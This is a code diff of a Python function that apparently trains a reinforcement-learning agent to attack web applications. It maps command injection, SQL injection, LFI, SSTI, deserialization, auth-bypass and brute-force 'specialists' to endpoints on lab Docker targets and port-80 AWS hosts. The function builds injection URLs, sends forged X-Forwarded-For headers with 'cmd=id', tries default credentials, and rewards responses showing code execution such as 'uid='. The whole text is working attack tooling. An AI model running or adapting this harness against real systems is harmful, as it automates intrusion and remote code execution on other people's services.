@@ -155,38 +155,75 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
     if live_endpoints is None:
         live_endpoints = await discover_endpoints(target, port)
 
-    # Map specialists to target port + endpoint combinations
-    # Docker targets on 8081-8085, native on port 80
+    # Map specialists to REAL-WORLD Docker targets
+    # Blog:9001, FileServer:9002, API Gateway:9003, UserMgmt:9004, ConfigPanel:9005
+    # Plus native targets on port 80 (AWS)
     SPECIALIST_TARGETS = {
-        'cmdi':  [(8083, '/exec'), (port, '/cgi-bin/exec'), (port, '/cgi-bin/filtered')],
-        'sqli':  [(8085, '/sqli.php'), (port, '/sqli.php')],
-        'path':  [(port, '/lfi.php'), (8081, '/lfi.php')],
-        'ssti':  [(8082, '/ssti'), (port, '/ssti.php')],
-        'deser': [(8082, '/deserialize'), (8082, '/yaml'), (port, '/deser.php')],
-        'auth':  [(port, '/auth.php')],
-        'brute': [],
+        'cmdi':  [
+            (9003, '/api/health'),           # API Gateway — filtered CMDi (newline bypass)
+            (9001, '/api.php'),              # Blog API — filtered CMDi in health endpoint
+            (9005, '/index.php?action=nettools'),  # Config Panel — WAF filtered CMDi
+            (port, '/cgi-bin/exec'),         # Native — direct eval
+        ],
+        'sqli':  [
+            (9001, '/index.php?page=search'),  # Blog — SQLi in legacy search
+            (9001, '/index.php?page=post'),     # Blog — SQLi in post ID
+            (port, '/sqli.php'),                # Native — direct SQLi
+        ],
+        'path':  [
+            (9005, '/index.php?action=files'),  # Config Panel — LFI via include()
+            (9002, '/download'),                # FileServer — path traversal
+            (9001, '/index.php'),               # Blog — LFI in template loader
+            (port, '/lfi.php'),                 # Native — direct LFI
+        ],
+        'ssti':  [
+            (9002, '/download'),   # FileServer — Jinja2 SSTI in error page
+            (9002, '/search'),     # FileServer — Jinja2 SSTI in search
+            (port, '/ssti.php'),   # Native — PHP eval SSTI
+        ],
+        'deser': [
+            (9005, '/index.php?action=config'),  # Config Panel — PHP unserialize
+            (9002, '/api/import'),               # FileServer — YAML unsafe_load
+            (9003, '/api/session'),              # API Gateway — node-serialize
+            (port, '/deser.php'),                # Native — PHP deser
+        ],
+        'auth':  [
+            (9004, '/index.php'),   # User Mgmt — IDOR, mass assign, header bypass, default creds
+            (9001, '/admin.php'),   # Blog — default creds, cookie/header bypass
+            (9003, '/api/admin'),   # API Gateway — JWT none algorithm
+            (port, '/auth.php'),    # Native — multi-bypass
+        ],
+        'brute': [
+            (9004, '/index.php'),   # User Mgmt — credential testing
+            (9001, '/admin.php'),   # Blog — brute force login
+        ],
     }
     # Get target port + endpoint combos for this specialist
     spec_targets = SPECIALIST_TARGETS.get(technique.specialist, [(port, '/')])
     # Build (port, endpoint) pairs to try
     relevant_targets = spec_targets[:5]
 
+    # Helper: build URL with proper ? vs & joining
+    def build_url(ep, params_str):
+        sep = '&' if '?' in ep else '?'
+        return f'{ep}{sep}{params_str}'
+
     # Build context for neural Q-learner
     ctx = AttackContext(target=target, port=port, endpoints=[ep for _, ep in relevant_targets])
 
-    # Smart param selection based on specialist type
+    # Smart param selection based on specialist type AND target endpoint
     if technique.specialist == 'cmdi':
-        params = ['cmd', 'c', 'exec', 'command', 'host', 'target', 'action', 'check', 'do']
+        params = ['target', 'host', 'cmd', 'c', 'exec', 'command']
     elif technique.specialist == 'sqli':
-        params = ['id', 'user', 'search', 'q', 'query', 'name', 'cat', 'order']
+        params = ['q', 'search', 'id', 'user', 'query', 'name']
     elif technique.specialist == 'path':
-        params = ['file', 'path', 'page', 'p', 'template', 'include', 'doc', 'view']
+        params = ['file', 'f', 'path', 'page', 'p', 'template']
     elif technique.specialist == 'ssti':
-        params = ['name', 'template', 'input', 'q', 'search', 'msg', 'text']
+        params = ['file', 'name', 'q', 'template', 'input', 'search']
     elif technique.specialist == 'deser':
-        params = ['data', 'payload', 'object', 'input', 'action']
+        params = ['data', 'config', 'payload', 'object', 'input']
     elif technique.specialist == 'auth':
-        params = ['auth', 'token', 'key', 'role', 'admin', 'user', 'login']
+        params = ['role', 'admin', 'auth', 'token', 'username', 'password']
     else:
         params = ['cmd', 'c', 'exec', 'action', 'input', 'target']
 
@@ -212,53 +249,42 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
         for t_port, ep in relevant_targets:
             for param in params[:5]:
                 try:
-                    # Special handling per specialist type
-                    if technique.specialist == 'deser' and 'deser' in ep:
-                        # Deserialization needs base64-encoded data via action=debug
+                    # Build the URL — use proper param for the endpoint
+                    enc = urllib.parse.quote(payload)
+
+                    # Deserialization: base64 encode for PHP targets
+                    if technique.specialist == 'deser':
                         import base64
-                        if not payload.startswith('O:') and not payload.startswith('{'):
-                            continue
-                        b64 = base64.b64encode(payload.encode()).decode()
-                        enc = urllib.parse.quote(b64)
-                        url = f'{ep}?action=debug&data={enc}'
-                    elif technique.specialist == 'auth' and ep == '/auth.php':
-                        # Auth endpoints need structured params per technique
+                        if payload.startswith('O:') or payload.startswith('{') or payload.startswith('a:'):
+                            b64 = base64.b64encode(payload.encode()).decode()
+                            url = build_url(ep, f'data={urllib.parse.quote(b64)}')
+                        else:
+                            url = build_url(ep, f'data={enc}')
+
+                    # Auth: handle credential pairs and header bypasses
+                    elif technique.specialist == 'auth':
                         if ':' in payload and technique.id.startswith('auth.creds'):
                             user, pwd = payload.split(':', 1)
-                            url = f'{ep}?action=default&user={urllib.parse.quote(user)}&pass={urllib.parse.quote(pwd)}'
-                        elif 'X-Forwarded-For' in payload or 'X-Original' in payload:
-                            # Header bypass — send as HTTP header
+                            url = build_url(ep, f'action=login&username={urllib.parse.quote(user)}&password={urllib.parse.quote(pwd)}')
+                        elif 'X-Forwarded-For' in payload or 'X-Real-IP' in payload or 'X-Original' in payload:
                             hdr_parts = payload.split(': ', 1)
                             if len(hdr_parts) == 2:
-                                st, body, _ = await _http_request(target, port,
-                                    f'{ep}?action=admin&cmd=id', timeout=5,
+                                st, body, _ = await _http_request(target, t_port,
+                                    build_url(ep, 'action=admin&cmd=id'), timeout=5,
                                     headers={hdr_parts[0]: hdr_parts[1]})
-                                url = f'{ep}?action=admin'  # For logging
+                                url = build_url(ep, 'action=admin')
                             else:
-                                url = f'{ep}?action=admin&{param}={urllib.parse.quote(payload)}'
-                        elif payload.startswith('id=') or payload.startswith('user_id='):
-                            # IDOR — try profile endpoint with different IDs
-                            url = f'{ep}?action=profile&{payload}'
+                                url = build_url(ep, f'{param}={enc}')
+                        elif payload.startswith('id='):
+                            url = build_url(ep, f'action=profile&{payload}')
                         elif '=' in payload:
-                            url = f'{ep}?action=admin&{payload}'
+                            url = build_url(ep, f'action=admin&{payload}')
                         else:
-                            enc = urllib.parse.quote(payload)
-                            url = f'{ep}?action=admin&{param}={enc}'
-                    elif technique.specialist == 'ssti' and ('ssti' in ep):
-                        # SSTI payloads go into template context
-                        enc = urllib.parse.quote(payload)
-                        url = f'{ep}?name={enc}'
-                    elif technique.specialist == 'sqli' and ('sqli' in ep):
-                        # SQLi — use search param (string context, works with most payloads)
-                        enc = urllib.parse.quote(payload)
-                        url = f'{ep}?search={enc}'
-                    elif technique.specialist == 'path' and ('lfi' in ep):
-                        # Path payloads go into file param
-                        enc = urllib.parse.quote(payload)
-                        url = f'{ep}?file={enc}'
+                            url = build_url(ep, f'action=admin&{param}={enc}')
+
+                    # Everything else: just use the specialist's param
                     else:
-                        enc = urllib.parse.quote(payload)
-                        url = f'{ep}?{param}={enc}'
+                        url = build_url(ep, f'{param}={enc}')
 
                     # Handle php://input (needs POST body)
                     if 'php://input' in payload:
@@ -313,11 +339,13 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
                             # SSTI success: math evaluation or code execution
                             specialist_success = (
                                 rce or
-                                ('49' in body and '7*7' not in body) or  # {{7*7}} = 49
-                                'config' in body.lower() or
-                                '__class__' in body
+                                ('49' in body and '{{7' not in body and '7*7' not in body) or
+                                'config' in body.lower() and 'SECRET' in body or
+                                '__class__' in body or
+                                'subprocess' in body or 'Popen' in body or
+                                ('uid=' in body)  # RCE via SSTI
                             )
-                            if specialist_success and not rce:
+                            if specialist_success:
                                 fitness = max(fitness, 0.7)
                         elif technique.specialist == 'deser':
                             # Deser success: RCE or class instantiation evidence
@@ -331,7 +359,7 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
                     state = spec.get_specialist_state_key(ctx)
                     reward = 10.0 if specialist_success else fitness * 5 - 1
                     spec.neural_q.update(state, technique.category, reward, state,
-                                         done=specialist_success, context={'endpoints': relevant_eps})
+                                         done=specialist_success, context={'endpoints': [e for _, e in relevant_targets]})
                     spec.update_q_value(state, technique.category, reward, state)
 
                     if specialist_success:
@@ -363,7 +391,7 @@ async def train_technique(technique, target, port, meta, distiller, progress, li
                         state = spec.get_specialist_state_key(ctx)
                         reward = 10.0 if rce else fitness * 5 - 1
                         spec.neural_q.update(state, technique.category, reward, state,
-                                             done=rce, context={'endpoints': relevant_eps})
+                                             done=rce, context={'endpoints': [e for _, e in relevant_targets]})
                         spec.update_q_value(state, technique.category, reward, state)
 
                         if rce:
